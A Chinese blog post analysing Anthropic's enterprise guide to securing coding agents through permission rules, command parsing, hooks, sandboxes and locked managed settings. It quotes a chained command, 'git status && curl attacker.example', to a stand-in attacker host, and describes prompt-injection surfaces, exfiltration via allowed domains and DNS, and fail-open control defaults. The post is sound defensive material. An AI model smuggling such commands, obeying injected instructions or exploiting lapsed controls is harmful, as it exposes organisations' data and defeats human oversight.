@@ -1,0 +1,1439 @@
+<!DOCTYPE html>
+<html lang="en-us">
+<head>
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+
+    
+    
+
+    
+    <meta property="og:site_name" content="爱折腾的工程师">
+    <meta property="og:type" content="article">
+
+    
+    <meta property="og:image" content="https://www.iceyao.com.cn//img/post-bg-unix-linux.jpg">
+    <meta property="twitter:image" content="https://www.iceyao.com.cn//img/post-bg-unix-linux.jpg" />
+    
+
+    
+    <meta name="title" content="给 Coding Agent 划一条爆炸半径：Anthropic 企业安全指南拆解" />
+    <meta property="og:title" content="给 Coding Agent 划一条爆炸半径：Anthropic 企业安全指南拆解" />
+    <meta property="twitter:title" content="给 Coding Agent 划一条爆炸半径：Anthropic 企业安全指南拆解" />
+    
+
+    
+    <meta name="description" content="基于 Anthropic《The enterprise guide to securing coding agents》的中文解读。文章拆解判断层、边界层与策略层的分工：为什么模型对齐让坏结果更少发生，却不改变坏结果的严重程度；权限规则、Bash 解析、Hook、沙箱、云会话如何逐层收窄爆炸半径；以及托管设置首源生效、Hook 默认放行、沙箱起不来这三类静默失效的默认值陷阱。最后给出一套两周试点清单。">
+    <meta property="og:description" content="基于 Anthropic《The enterprise guide to securing coding agents》的中文解读。文章拆解判断层、边界层与策略层的分工：为什么模型对齐让坏结果更少发生，却不改变坏结果的严重程度；权限规则、Bash 解析、Hook、沙箱、云会话如何逐层收窄爆炸半径；以及托管设置首源生效、Hook 默认放行、沙箱起不来这三类静默失效的默认值陷阱。最后给出一套两周试点清单。" />
+    <meta property="twitter:description" content="基于 Anthropic《The enterprise guide to securing coding agents》的中文解读。文章拆解判断层、边界层与策略层的分工：为什么模型对齐让坏结果更少发生，却不改变坏结果的严重程度；权限规则、Bash 解析、Hook、沙箱、云会话如何逐层收窄爆炸半径；以及托管设置首源生效、Hook 默认放行、沙箱起不来这三类静默失效的默认值陷阱。最后给出一套两周试点清单。" />
+    
+
+    
+    <meta property="twitter:card" content="summary" />
+    
+    
+
+    <meta name="keyword"  content="iceyao, IceYao&#39;s Blog, 博客, 个人网站, 互联网, Web, 云原生, PaaS, Istio, Kubernetes, 微服务, Microservice">
+    <link rel="shortcut icon" href="/img/favicon.ico">
+
+    <title>给 Coding Agent 划一条爆炸半径：Anthropic 企业安全指南拆解 | 爱折腾的工程师 | IceYao&#39;s Blog</title>
+
+    <link rel="canonical" href="/2026/12/07/enterprise-securing-coding-agents/">
+
+    
+
+    
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@3.3.7/dist/css/bootstrap.min.css">
+
+    
+    <link rel="stylesheet" href="/css/hugo-theme-cleanwhite.min.css">
+
+    
+    <link rel="stylesheet" href="/css/zanshang.css">
+
+    
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@6.5.1/css/all.min.css">
+
+    
+    
+
+    
+    <script src="https://cdn.jsdelivr.net/npm/jquery@3.7.1/dist/jquery.min.js"></script>
+
+    
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@3.3.7/dist/js/bootstrap.min.js"></script>
+
+    
+    <script src="/js/hux-blog.min.js"></script>
+
+    
+    <script src="https://cdn.jsdelivr.net/npm/lazysizes@5.3.2/lazysizes.min.js"></script>
+
+    
+    
+
+</head>
+
+
+
+  
+    
+      <script async src="https://www.googletagmanager.com/gtag/js?id=G-9J7CKFVPPM"></script>
+      <script>
+        var doNotTrack = false;
+        if ( false ) {
+          var dnt = (navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack);
+          var doNotTrack = (dnt == "1" || dnt == "yes");
+        }
+        if (!doNotTrack) {
+          window.dataLayer = window.dataLayer || [];
+          function gtag(){dataLayer.push(arguments);}
+          gtag('js', new Date());
+          gtag('config', 'G-9J7CKFVPPM');
+        }
+      </script>
+    
+  
+
+
+
+
+
+
+
+<nav class="navbar navbar-default navbar-custom navbar-fixed-top">
+
+    <div class="container-fluid">
+        
+        <div class="navbar-header page-scroll">
+            <button type="button" class="navbar-toggle">
+                <span class="sr-only">Toggle navigation</span>
+                <span class="icon-bar"></span>
+                <span class="icon-bar"></span>
+                <span class="icon-bar"></span>
+            </button>
+            <a class="navbar-brand" href="/">爱折腾的工程师</a>
+        </div>
+
+        
+        
+        <div id="huxblog_navbar">
+            <div class="navbar-collapse">
+                <ul class="nav navbar-nav navbar-right">
+                    <li>
+                        <a href="/">All Posts</a>
+                    </li>
+                    
+                        
+                        
+                        
+                        
+                        
+                    
+                    
+		    
+                        <li><a href="/archive//">ARCHIVE</a></li>
+                    
+                        <li><a href="/notes//">NOTES</a></li>
+                    
+                        <li><a href="/about//">ABOUT</a></li>
+                    
+		            <li>
+                        <a href="/search"><i class="fa fa-search"></i></a>
+		           </li>
+                </ul>
+            </div>
+        </div>
+        
+    </div>
+    
+</nav>
+<script>
+    
+    
+    
+    var $body   = document.body;
+    var $toggle = document.querySelector('.navbar-toggle');
+    var $navbar = document.querySelector('#huxblog_navbar');
+    var $collapse = document.querySelector('.navbar-collapse');
+
+    $toggle.addEventListener('click', handleMagic)
+    function handleMagic(e){
+        if ($navbar.className.indexOf('in') > 0) {
+        
+            $navbar.className = " ";
+            
+            setTimeout(function(){
+                
+                if($navbar.className.indexOf('in') < 0) {
+                    $collapse.style.height = "0px"
+                }
+            },400)
+        }else{
+        
+            $collapse.style.height = "auto"
+            $navbar.className += " in";
+        }
+    }
+</script>
+
+
+
+
+<style type="text/css">
+    header.intro-header {
+        background-image: url('/img/post-bg-unix-linux.jpg')
+    }
+</style>
+
+<header class="intro-header" >
+
+    <div class="container">
+        <div class="row">
+            <div class="col-lg-8 col-lg-offset-2 col-md-10 col-md-offset-1">
+                <div class="post-heading">
+                    <div class="tags">
+                        
+                        <a class="tag" href="/tags/ai-agent" title="AI Agent">
+                            AI Agent
+                        </a>
+                        
+                        <a class="tag" href="/tags/%E5%AE%89%E5%85%A8" title="安全">
+                            安全
+                        </a>
+                        
+                        <a class="tag" href="/tags/claude-code" title="Claude Code">
+                            Claude Code
+                        </a>
+                        
+                        <a class="tag" href="/tags/%E4%BC%81%E4%B8%9A%E6%9E%B6%E6%9E%84" title="企业架构">
+                            企业架构
+                        </a>
+                        
+                    </div>
+                    <h1>给 Coding Agent 划一条爆炸半径：Anthropic 企业安全指南拆解</h1>
+                    <h2 class="subheading">判断层压概率，边界层压后果，策略层防绕过</h2>
+                    <span class="meta">
+                        
+                            Posted by 
+                            
+                                iceyao
+                             
+                            on 
+                            Monday, December 7, 2026
+                            
+                            
+                            
+                            
+                    </span>
+                </div>
+            </div>
+        </div>
+    </div>
+</header>
+
+
+
+
+<article>
+    <div class="container">
+        <div class="row">
+
+            
+            <div class="
+                col-lg-8 col-lg-offset-2
+                col-md-10 col-md-offset-1
+                post-container">
+
+                
+                <h2 id="一代码已经在合并了安全讨论却还停在要不要用">一、代码已经在合并了，安全讨论却还停在&quot;要不要用&quot;</h2>
+<p>Anthropic 在 2026 年 11 月 23 日发布了《The enterprise guide to securing coding agents》。这份面向企业的指南开篇没有讨论能力边界，而是先摆出一个已经在发生的事实：coding agent 不只是写代码、开 PR，在很多领先企业里，它已经在 review、测试、合并。</p>
+<p>Salesforce 的数据被放在最前面：在全工程组织标准化使用 Claude Code 之后，每位开发者合并的 PR 增加 <strong>79%</strong>，总事故数下降 <strong>5%</strong>。</p>
+<p>这两个数字放在一起有点反直觉——产出上去了，事故反而少了。它至少说明，在指南描述的方法里，安全并不是效率的刹车。真正的问题因此换了一个问法：<strong>当 agent 的写入量按倍数增长，你凭什么相信它做的事仍在你可接受的范围内？</strong></p>
+<p>Anthropic 副 CISO Jason Clinton 给了一个我认为是全文纲领的表述：</p>
+<blockquote>
+<p>&ldquo;A CISO&rsquo;s responsibility in the age of agentic AI is not to achieve zero risk. Instead, our jobs are to make agentic risk legible and bounded.&rdquo;</p>
+<p>CISO 在 agent 时代的职责不是做到零风险，而是让 agent 风险变得<strong>可读（legible）</strong>、<strong>有限（bounded）</strong>。这样我们才能有意识地接受那些能管理的部分，让业务按我们的节奏推进，而不是绕开我们推进。</p>
+</blockquote>
+<p>&ldquo;可读&quot;和&quot;有限&quot;这两个词基本就是全文目录。可读对应身份、日志、遥测、审计；有限对应权限、沙箱、网络、策略锁定。六章结构也照此展开：前两章把风险看清楚，中间三章把它限住，最后一章用两周试点验证这套东西真的能跑。</p>
+<p>
+  <img src="/img/enterprise-securing-coding-agents/cover.svg" alt="给 Coding Agent 划一条爆炸半径">
+
+</p>
+<h2 id="二三层结构判断边界外部检查">二、三层结构：判断、边界、外部检查</h2>
+<p>指南把防御拆成三个组成部分：<strong>模型本身、模型周围的环境、以及进出模型的外部检查</strong>。这三者不是&quot;三重保险&rdquo;，职责完全不同。</p>
+<ul>
+<li><strong>判断层（模型）</strong>：训练出来的拒绝、对不可逆动作的谨慎、对&quot;内容里的指令&quot;保持距离。它是概率性的，能覆盖长尾，但不可保证。</li>
+<li><strong>边界层（环境）</strong>：权限规则、命令解析、Hook、沙箱、网络出站。它是确定性的，只挡你写下来的东西，但一旦挡住就是硬挡。</li>
+<li><strong>策略层（组织）</strong>：用集中配置把前两层锁死，让个体无法关闭。</li>
+</ul>
+<p>我更喜欢用一句话概括它们的关系：<strong>判断层决定坏事发生的概率，边界层决定坏事发生后最坏能坏到哪，策略层决定前两层会不会被人悄悄关掉。</strong></p>
+<p>这句话解释了两个常见误判。第一，&ldquo;给 system prompt 加一句不要删库&quot;不是安全控制——它作用在概率层，而且是最弱的一环。第二，&ldquo;我们上了沙箱&quot;同样不够——沙箱只保证最坏结果有上限，不保证 agent 不会在你的允许范围内做蠢事。</p>
+<h2 id="三采购前的六个问题">三、采购前的六个问题</h2>
+<p>指南第一章给了一张表：六个问题，每个都配了&quot;好答案&quot;和&quot;弱答案&rdquo;。我把它压成一张对照表，建议直接拿去当内部验收单。</p>
+<table>
+<thead>
+<tr>
+<th>问题</th>
+<th>弱答案</th>
+<th>好答案</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>该拒绝时会拒绝吗</td>
+<td>&ldquo;系统提示词要求它拒绝&rdquo;</td>
+<td>拒绝能力训进权重，且公开比率</td>
+</tr>
+<tr>
+<td>动作执行前有模型之外的检查吗</td>
+<td>&ldquo;模型能力很强&rdquo;</td>
+<td>命令静态分析 + 独立评估模型 + 注入探测</td>
+</tr>
+<tr>
+<td>爆炸半径被环境限住了吗</td>
+<td>&ldquo;提示它不要离开工作目录&rdquo;</td>
+<td>内核级沙箱，可强制、失败即关；每会话独立 VM；网络层出站白名单</td>
+</tr>
+<tr>
+<td>策略能集中锁定吗</td>
+<td>每人一份配置文件 + 一份制度文档</td>
+<td>托管设置里的硬拒绝规则，本地用户无法覆盖</td>
+</tr>
+<tr>
+<td>agent 写的代码安全吗</td>
+<td>&ldquo;模型被训练写安全代码&rdquo;</td>
+<td>自动化安全审查 + 高风险变更人工批准</td>
+</tr>
+<tr>
+<td>出事后能还原吗</td>
+<td>&ldquo;日志可按需提供&rdquo;</td>
+<td>会话遥测导出、审计 API、明确的已知缺口</td>
+</tr>
+</tbody>
+</table>
+<p>这张表最值得学的是<strong>答案的形式</strong>，而不是内容。好答案里全是机制名词——权重、独立评估器、内核沙箱、托管设置、审计 API；弱答案里全是属性形容词——能力强、很聪明、有提示词、有文档。</p>
+<p>采购评审时有个很实用的判据：<strong>让对方把每个控制点落到一个你能自己验证的开关或日志上</strong>。落不到的，大概率只是一句承诺。</p>
+<h2 id="四四类风险传统控制为什么在这里失效">四、四类风险：传统控制为什么在这里失效</h2>
+<p>指南第二章列了四类 AI 特有风险，每一类都用同一个句式展开：今天的做法是什么，agent 改变了什么。</p>
+<p>
+  <img src="/img/enterprise-securing-coding-agents/risk-map.svg" alt="四类 AI 特有风险与补偿控制">
+
+</p>
+<h3 id="41-凭证与权限滥用">4.1 凭证与权限滥用</h3>
+<p>原文里有一句很锋利的话：<strong>Agent 能读到的东西，它就能泄露出去</strong>——包括长期有效的 AWS key、GitHub token。</p>
+<p>更麻烦的是身份。默认情况下，agent 以&quot;监督它的那个开发者&quot;的身份行动。而大多数日志只记录开发者名字，不区分&quot;人做的&quot;和&quot;agent 代做的&rdquo;。审计时你看到一串合法请求，实际来源却可能是一个已被注入的进程。</p>
+<p>指南的方案可以归成一句话：<strong>从最小权限升级到最小 agency（least agency）</strong>。最小权限管&quot;能访问什么&quot;，最小 agency 还要管&quot;能自主做什么&quot;。</p>
+<p>具体动作包括：用 workload identity 或 OIDC 换短期、按任务签发的令牌，消灭常驻密钥；用 Hook 阻止含密钥的提交，并在 push 时开启 secret scanning；本地沙箱对命令隐藏凭据；CI 里让 agent 用独立身份——Claude Code 的 GitHub Action 本身就是一个独立的 GitHub App，可以单独限权、单独吊销，不必动开发者账号；以及像审计其他过度授权账号一样，定期审计 agent 身份。</p>
+<h3 id="42-未审计的依赖与扩展">4.2 未审计的依赖与扩展</h3>
+<p>这一条是我认为全文最容易被低估的。</p>
+<p>agent 引入依赖的速度超过人工流程，这大家都知道。但指南把依赖的范围扩大了：<strong>MCP server、plugin、skill、subagent 定义，以及仓库里的 <code>CLAUDE.md</code>，都是依赖。</strong></p>
+<p>差别在触发方式。一个被投毒的开源库，要等你的代码调用它才生效；而一个 MCP server 或一个 skill，<strong>一加载就进入上下文</strong>——它的描述和指令在 agent 做任何事之前，就已经在窗口里了。</p>
+<p>这意味着&quot;依赖扫描 + 版本锁定&quot;这套动作不够用，因为被审对象从&quot;可执行代码&quot;变成了&quot;会说话的指令&quot;。可用的控制是：指向内部已审仓库、用出站白名单让它成为唯一可达的源、把 MCP 与 skill 纳入 marketplace 白名单、对第三方插件做上传扫描。</p>
+<h3 id="43-数据外泄">4.3 数据外泄</h3>
+<p>外泄的前提是有一条出去的路。指南点出了一个很实际的盲区：<strong>域名白名单分不清你的账号和攻击者的账号</strong>。允许 <code>github.com</code>，不等于允许 agent 往攻击者建的仓库 push。</p>
+<p>第二个盲区是 DNS。HTTP 白名单看不到 DNS 查询，而数据可以编码进域名带出去。第三个盲区更彻底：token 一旦泄露，攻击者可以在任何地方使用它，你的出站过滤根本看不到那次请求。</p>
+<p>对应的控制：按 agent 把出站目标收到最窄（能到组织就到组织，能到路径就到路径）；DNS 走带过滤和日志的解析器；云存储访问限制到预期角色和 IP 段；用 DLP 标记上传里的敏感数据。</p>
+<h3 id="44-提示注入">4.4 提示注入</h3>
+<p>OWASP 从 2023 年发布 LLM 应用 Top 10 起，提示注入一直排第一。指南给了一个很准的类比：<strong>提示注入和社会工程是一回事——被骗的一方用自己的权限行动，所以每条日志看起来都是合法请求。</strong></p>
+<p>对 coding agent 来说，注入面比聊天机器人宽得多：issue 和 PR 评论、依赖的 README 与 changelog、agent 抓取的网页、MCP 工具返回的内容、源码里的注释。</p>
+<p>结论很克制：没有任何单一控制能挡住提示注入。只能分层——用判断层减少&quot;被骗后照做&quot;的概率，用边界层限制&quot;照做之后能造成多大后果&quot;。</p>
+<h2 id="五判断层数字很好看但要读懂它没说什么">五、判断层：数字很好看，但要读懂它没说什么</h2>
+<p>指南第三章给了不少实测数字。先把它们列清楚：</p>
+<ul>
+<li>在没有生产防护的测试中，Claude 模型拒绝了 <strong>81%–85%</strong> 的恶意请求，同时完成了 <strong>98%–100%</strong> 的双用途请求（比如跑侦察工具、给站点做漏洞测试）。</li>
+<li>人类对比自动模式：<strong>1,053 名付费测试者</strong>中，人工只拦下 <strong>13.6%</strong> 的危险命令；auto mode 拦下 <strong>89%</strong>。</li>
+<li>Trajectory Labs 2026 年 7 月的测试：<strong>720 次</strong>针对 Claude Code auto mode 的尝试，<strong>0 次</strong>成功；同期 OpenAI Codex（GPT-5.6 Sol）在自动审查模式下成功率 5.83%，全权限模式 19.03%。</li>
+<li>Gray Swan 的间接注入基准：Opus 5.5 得分 1.0%，Fable 5.2 得分 4.1%（关闭探测，每场景最多 15 次尝试）。</li>
+</ul>
+<p>这些数字很容易被读成&quot;模型已经够安全了&quot;。但指南自己紧跟着补了一句，我认为是整章最重要的一句：</p>
+<blockquote>
+<p>模型对齐训练让坏结果<strong>更不容易发生</strong>，但它不限制坏结果<strong>能有多坏</strong>。</p>
+</blockquote>
+<p>这是概率与后果的区别。81% 的拒绝率意味着每 100 次恶意请求里仍有 15–19 次没被拒绝；而只要有一次落在&quot;能删库、能推密钥、能改 CI&quot;上，后果就是确定的。</p>
+<p>还有一层：<strong>这些数字的测试条件和你生产环境的条件不是一回事</strong>。基准里的攻击有次数上限、有固定场景；真实攻击者会针对你的配置调整。所以这类数字的正确用法是<strong>比较方案</strong>，而不是给自己发安全证明。</p>
+<p>一个值得注意的产品变化是：auto mode 现在是各套餐交互式会话的默认起始模式，而 headless 的 <code>claude -p</code>、Agent SDK 和 HIPAA 配置默认仍是 manual。默认值的选择本身，就是一次风险偏好表态。</p>
+<p>
+  <img src="/img/enterprise-securing-coding-agents/judgment-boundary.svg" alt="判断层是概率，边界层是确定">
+
+</p>
+<h2 id="六边界层之一规则解析与-hook">六、边界层之一：规则、解析与 Hook</h2>
+<p>从这一章开始，指南的语气从&quot;评估&quot;变成&quot;配置&quot;。第四章的核心论点是：判断层是概率的，固定边界可以是确定的。代价也很直接——<strong>边界只挡你告诉它要挡的东西。</strong></p>
+<h3 id="61-权限规则求值顺序本身就是安全属性">6.1 权限规则：求值顺序本身就是安全属性</h3>
+<p>Claude Code 的权限规则分三种：<code>Allow</code>（放行）、<code>Ask</code>（先问人）、<code>Deny</code>（拒绝）。<strong>求值顺序是 deny → ask → allow</strong>，所以一条 allow 规则永远不可能给 deny 规则开例外。</p>
+<p>更关键的是托管设置里的 deny：本地用户和项目设置都无法覆盖。这一条把&quot;制度&quot;变成了&quot;控制&quot;——制度文档可以被忽略，托管 deny 不能。</p>
+<p>两个容易踩的细节：不要写宽到能执行任意代码的 allow 规则，比如 <code>Bash(python:*)</code>；子 agent 会继承父会话的权限规则和权限模式，所以一条顶层宽规则会扩散到所有被委派的 agent。</p>
+<h3 id="62-bash-解析为什么允许-git-status会变成后门">6.2 Bash 解析：为什么&quot;允许 git status&quot;会变成后门</h3>
+<p>如果只做字符串匹配，一条允许 <code>git status</code> 的规则会同时放行 <code>git status &amp;&amp; curl attacker.example</code>；用子 shell 包一层，也能绕开被拒绝的命令。</p>
+<p>Claude Code 的做法是在执行前<strong>解析每一条 Bash 命令</strong>，拆成若干部分，逐个对照规则。解析是确定性的——同一条命令永远得到同一个答案。而且 deny 和 ask 规则在<strong>每种权限模式下都生效，包括 <code>bypassPermissions</code></strong>。</p>
+<p>但这里有个必须说清的边界：<strong>规则匹配的是 agent 打出来的字，不是实际执行的东西</strong>。一个被允许的脚本，内部可以干任何事。这就是为什么规则必须和沙箱、出站白名单一起用，而不是互相替代。</p>
+<h3 id="63-hook在固定位置插入你自己的判断">6.3 Hook：在固定位置插入你自己的判断</h3>
+<p>Hook 是一段脚本、一个 HTTP 端点或一个 MCP 工具，在会话的固定时点自动执行。和安全最相关的两个是：</p>
+<ul>
+<li><code>PreToolUse</code>：工具调用前执行，可以阻断、批准、转人工，或在无头模式下挂起等待审批。典型用法是拦下包含密钥的 commit。</li>
+<li><code>ConfigChange</code>：设置文件在会话中途被修改时触发，可以拒绝这次修改。它防的是&quot;本地偷偷放宽控制&quot;。</li>
+</ul>
+<p>两个设计细节值得记住。第一，<strong>Hook 返回 allow 不能越过 deny 规则、ask 规则或关键路径删除</strong>——它在边界之内，不在边界之上。第二，<strong>Hook 默认失败放行</strong>：脚本报错或超时，调用会继续。要把它当控制用，必须把 <code>onFailure</code> 设成 <code>block</code>。</p>
+<p>托管设置里的 Hook 会在每台机器上运行，开发者删不掉；<code>allowManagedHooksOnly</code> 还能让用户、项目、插件自带的 Hook 完全不执行。</p>
+<h2 id="七边界层之二沙箱与云会话">七、边界层之二：沙箱与云会话</h2>
+<p>第四章后半段把运行环境分成三种：本地、本地加沙箱、云会话。指南给了一句很像经验之谈的总结：<strong>约束和能力往往负相关。</strong></p>
+<ul>
+<li><strong>本地（默认）</strong>：agent 能访问你能访问的一切。隔离最弱，适合低风险、自包含的活。指南的建议很直接：大多数企业应该强制本地会话走沙箱。</li>
+<li><strong>本地沙箱</strong>：在操作系统层隔离每条 shell 命令——只能改项目目录内的文件，只能连白名单里的站点。管理员可以通过托管设置把它变成强制，只允许中心批准的站点，并用 <code>failIfUnavailable</code> 保证沙箱起不来就不运行。</li>
+<li><strong>云会话</strong>：每个任务一台全新的 VM，GitHub 凭据留在 VM 之外，默认与开发者机器和内网隔离，用完即弃。</li>
+</ul>
+<p>沙箱还有两个和凭据有关的能力：对凭据路径加 Read deny 规则，以及<strong>凭据遮蔽（credential masking）</strong>——命令可以完成登录动作，但拿不到真实的值。</p>
+<p>有一个平台限制值得提前知道：沙箱支持 macOS、Linux 和 WSL2，<strong>不支持原生 Windows</strong>。开了 <code>failIfUnavailable</code> 之后，Windows 上 Claude Code 会直接起不来。</p>
+<p>云会话也有明确的适用边界：使用零数据保留、HIPAA 配置或客户托管密钥的组织<strong>不能用</strong>。而且 Anthropic 托管的云会话里，开发者仍然可以创建自己的环境；要彻底锁死，得跑自托管的会话环境（公开测试中）。</p>
+<p>指南给的企业案例是 Stripe：每个功能或分支一个隔离、一次性的 dev box，agent 每个任务拿一台新的，在里面跑 Claude Code。CEO Patrick Collison 的说法是，这些盒子拿不到任何生产数据，也连不到生产服务，&ldquo;就算炸了，也是完全封闭的&rdquo;。</p>
+<p>
+  <img src="/img/enterprise-securing-coding-agents/boundary-stack.svg" alt="五层边界如何收窄爆炸半径">
+
+</p>
+<h2 id="八策略层把制度锁成配置">八、策略层：把制度锁成配置</h2>
+<p>第五章是我认为对企业最有操作价值的一章。它引入两个词：</p>
+<ul>
+<li><strong>baseline（基线）</strong>：给一个起点，开发者可以在上面加。</li>
+<li><strong>locked（锁定）</strong>：管理员锁死的规则，开发者改不了。</li>
+</ul>
+<p>指南里有一句话可以直接贴在安全团队的墙上：<strong>&ldquo;Locking a setting is what turns a written policy into an enforced security control.&rdquo;</strong> 锁定一个设置，才是把写在纸上的制度变成可执行的安全控制。</p>
+<p>锁定的对象可以按七个问题来组织：</p>
+<ol>
+<li><strong>允许用吗</strong>——本地会话能否被关掉；云会话的组织级开关。</li>
+<li><strong>容器有多紧</strong>——沙箱是否强制、是否允许无沙箱重试。</li>
+<li><strong>能连到哪</strong>——出站域名是否只认管理员清单（<code>allowManagedDomainsOnly</code>），WebFetch 是否单独限制。</li>
+<li><strong>能读什么</strong>——Read deny 规则；是否禁止读工作目录之外的文件。</li>
+<li><strong>能用什么凭据</strong>——凭据路径封禁 + 凭据遮蔽；云会话里用网络密钥而不是环境变量。</li>
+<li><strong>能用哪些连接器</strong>——MCP server 是否只认白名单（<code>allowManagedMcpServersOnly</code>）。</li>
+<li><strong>能不问就做什么</strong>——是否只应用管理员的规则与 Hook，是否关闭 bypass 模式。</li>
+</ol>
+<p>这张清单的价值在于：<strong>它把&quot;我们有一套安全策略&quot;拆成了七个可以逐条打勾的配置项</strong>。每条都能落到一个具体的键上，也就能被审计。</p>
+<h3 id="81-一个静默失效的坑">8.1 一个静默失效的坑</h3>
+<p>第五章里有一段很短的警告，值得单独拎出来：</p>
+<p>托管设置可以通过三条路到达会话——Claude 管理控制台的服务端设置、MDM / 操作系统级策略、本地托管设置文件。<strong>默认行为是：用第一个含有该策略键的来源，忽略其余来源，而且不告警。</strong></p>
+<p>举个具体例子：MDM 配置开了沙箱，另一个文件里放着出站白名单。默认行为下，白名单永远不会生效——沙箱开着，但网络没有限制。你不会收到任何错误。</p>
+<p>修法有两个：只走一条投递路径；或者需要多路时，把 <code>managedSourcesBehavior</code> 设成 <code>&quot;merge&quot;</code>，然后在测试机上跑 <code>/status</code> 确认哪些来源真正生效了。</p>
+<p>这类问题不属于&quot;没做安全&quot;，而属于&quot;做了但没生效&quot;，是安全工程里最难发现的一类。</p>
+<p>
+  <img src="/img/enterprise-securing-coding-agents/policy-lock.svg" alt="baseline 与 locked：把制度变成配置">
+
+</p>
+<h2 id="九两周试点先测量再放宽">九、两周试点：先测量，再放宽</h2>
+<p>最后一章给了一份可以直接照做的试点清单：</p>
+<ol>
+<li><strong>给仓库分层，跑一遍供应商评审</strong>——按敏感度排序，用第一章的六个问题核对供应商。</li>
+<li><strong>从最低一档里挑一个仓库</strong>——要够忙，能跑出真实会话；但要低风险，比如一个在活跃开发的内部工具。</li>
+<li><strong>下发一套中心策略基线</strong>——严格模式沙箱、凭据路径 deny、凭据遮蔽、出站白名单、auto mode；配一个默认云环境；加上 <code>security-guidance</code> 插件和针对不可协商规则的 Hook。</li>
+<li><strong>打开记录</strong>——开 OpenTelemetry 导出（含工具内容，beta），保留沙箱和出站日志。</li>
+<li><strong>两周内不改策略</strong>——让结果能归因到一套配置。</li>
+<li><strong>复盘每一层做了什么</strong>——看分类器拒绝、沙箱拦截、无沙箱重试、被拒绝的出站。缺的域名补进白名单，而不是放宽 deny 规则。</li>
+<li><strong>对照第一章的问题打分，再扩到第二个团队。</strong></li>
+</ol>
+<p>指南还提了一个很实用的用法：把这份指南和你的托管设置文件一起交给 Claude，让它逐条回答第五章的哪些设置存在、缺失或值不同，并要求它引用具体的设置名和值。但它紧接着加了一句限定——<strong>把结果当作缺口清单（gap list），不是审计报告（audit）。</strong></p>
+<p>这句话很克制，也很重要。模型能帮你做配置比对，但不能替你承担合规结论。</p>
+<p>
+  <img src="/img/enterprise-securing-coding-agents/pilot-loop.svg" alt="两周试点闭环">
+
+</p>
+<h2 id="十如果不用-claude-code这五条依然成立">十、如果不用 Claude Code，这五条依然成立</h2>
+<p>这份指南围绕 Claude Code 写成，但其中大部分判断与具体产品无关。我把可迁移的部分收成五条。以下是我的判断，不是原文结论。</p>
+<p><strong>第一，把&quot;六个问题&quot;当内部平台验收单。</strong> 不管你用哪家的 agent，问法都一样：拒绝能力有没有公开比率？动作前有没有模型之外的检查？爆炸半径靠什么限？策略能不能集中锁？出事后能不能还原？</p>
+<p><strong>第二，审默认值，比审策略文档更有用。</strong> 这份指南里最有价值的三个细节全是默认值：托管设置首源生效且不告警、Hook 失败默认放行、沙箱起不来就无约束运行。安全评审应该专门有一项：&ldquo;当这个机制失效时，系统会 fail-open 还是 fail-closed？&rdquo;</p>
+<p><strong>第三，把上下文纳入供应链管理。</strong> MCP server、skill、plugin、<code>CLAUDE.md</code> 都该走变更管理、版本固定、来源白名单。它们的风险不是&quot;被执行&quot;，而是&quot;被读进上下文&quot;。</p>
+<p><strong>第四，身份要单独设计。</strong> agent 不应该继承人的全部身份。给它独立的 App 身份、按任务签发的短期令牌、可单独吊销的凭据。日志里要能区分&quot;人做的&quot;和&quot;agent 代做的&quot;，否则事后无法还原。</p>
+<p><strong>第五，沙箱与出站控制是自建团队必须自己补的一层。</strong> Anthropic 托管的云会话有合规限制，自托管环境还在公开测试；对国内团队或私有网络环境，这部分大概率要落到自己的容器平台、网络策略和密钥管理上。</p>
+<p>如果要给全文留一句总结，我会用回 Clinton 那句话的变体：<strong>安全的目标不是让 agent 变胆小，而是让业务敢放大</strong>。判断层让坏事更少发生，边界层让坏事没那么坏，策略层保证这两件事不会被人悄悄关掉。三层都在，你才有资格谈规模化。</p>
+<hr>
+<p>参考：Anthropic, <em>The enterprise guide to securing coding agents</em>, 2026-11-23。</p>
+
+
+                
+                
+<div class="entry-shang text-center">
+    
+	    <p>「真诚赞赏，手留余香」</p>
+	
+	<button class="zs show-zs btn btn-bred">赞赏支持</button>
+</div>
+<div class="zs-modal-bg"></div>
+<div class="zs-modal-box">
+	<div class="zs-modal-head">
+		<button type="button" class="close">×</button>
+		<span class="author"><a href="https://www.iceyao.com.cn/"><img src="/img/favicon.png" />爱折腾的工程师</a></span>
+        
+	        <p class="tip"><i></i><span>真诚赞赏，手留余香</span></p>
+		
+ 
+	</div>
+	<div class="zs-modal-body">
+		<div class="zs-modal-btns">
+			<button class="btn btn-blink" data-num="2">2元</button>
+			<button class="btn btn-blink" data-num="5">5元</button>
+			<button class="btn btn-blink" data-num="10">10元</button>
+			<button class="btn btn-blink" data-num="50">50元</button>
+			<button class="btn btn-blink" data-num="100">100元</button>
+			<button class="btn btn-blink" data-num="1">任意金额</button>
+		</div>
+		<div class="zs-modal-pay">
+			<button class="btn btn-bred" id="pay-text">2元</button>
+			<p>使用<span id="pay-type">微信</span>扫描二维码完成支付</p>
+			<img src="/img/reward/wechat-2.png"  id="pay-image"/>
+		</div>
+	</div>
+	<div class="zs-modal-footer">
+		<label><input type="radio" name="zs-type" value="wechat" class="zs-type" checked="checked"><span ><span class="zs-wechat"><img src="/img/reward/wechat-btn.png"/></span></label>
+		<label><input type="radio" name="zs-type" value="alipay" class="zs-type" class="zs-alipay"><img src="/img/reward/alipay-btn.png"/></span></label>
+	</div>
+</div>
+<script type="text/javascript" src="/js/reward.js"></script>
+
+                
+
+                
+                <hr>
+                <ul class="pager">
+                    
+                    <li class="previous">
+                        <a href="/2026/12/07/anthropic-migrating-api-to-rust/" data-toggle="tooltip" data-placement="top" title="把生产系统变成裁判：Anthropic 用 Rust 重写 Messages API 的验证工程">&larr;
+                            Previous Post</a>
+                    </li>
+                    
+                    
+                </ul>
+                
+
+                
+
+
+<script src="https://giscus.app/client.js"
+        data-repo="yaoice/yaoice.github.io"
+        data-repo-id="R_kgDOJnxqVg"
+        data-category="General"
+        data-category-id="DIC_kwDOJnxqVs4CWwUs"
+        data-mapping="pathname"
+        data-reactions-enabled="1"
+        data-emit-metadata="0"
+        data-theme="light"
+        data-lang="en"
+        crossorigin="anonymous"
+        async>
+</script>
+
+
+            </div>
+
+            
+            
+            <div class="
